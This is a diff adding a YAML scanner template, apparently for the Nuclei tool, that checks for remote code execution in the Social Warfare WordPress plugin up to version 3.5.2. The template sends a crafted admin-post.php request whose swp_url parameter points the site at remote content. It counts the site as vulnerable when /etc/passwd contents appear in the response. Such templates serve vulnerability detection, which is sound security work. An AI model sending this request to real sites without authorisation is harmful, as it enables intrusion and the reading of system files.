@@ -1,0 +1,37 @@
+id: wp-social-warfare-rce
+info:
+  name: Social Warfare <= 3.5.2 - Remote Code Execution
+  severity: critical
+  tags:
+  - wordpress
+  - wpscan
+  - wp-plugin
+  - wp
+  - social-warfare
+  - rce
+  - vuln
+requests:
+- raw:
+  - 'GET /wp-admin/admin-post.php?swp_debug=load_options&swp_url={{path}} HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: body
+    condition: or
+    words:
+    - No changes made
+  - type: status
+    status:
+    - 500
+fingerprint:
+  technologies:
+  - wordpress
